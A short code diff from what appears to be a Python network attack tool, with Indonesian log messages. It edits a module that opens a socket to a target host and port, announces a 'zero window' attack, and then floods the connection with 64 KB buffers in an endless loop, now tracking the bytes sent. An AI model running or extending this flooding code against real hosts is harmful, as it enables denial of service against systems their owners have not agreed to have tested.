@@ -24,14 +24,14 @@ def execute(options, net, log):
     s.connect((host, port))
     log.printi(f"Zero window aktif di {host} : {port}")
 
-    data = b"\n" * 65536
+    data = b"A" * 65536
     total = 0
     try:
         while True:
             time.sleep(1)
             try:
-                s.send(data)
-                total += 1
+                r = s.send(data)
+                total += r
             except OSError:
                 return
             log.prints("Sukses di kirim:", total)
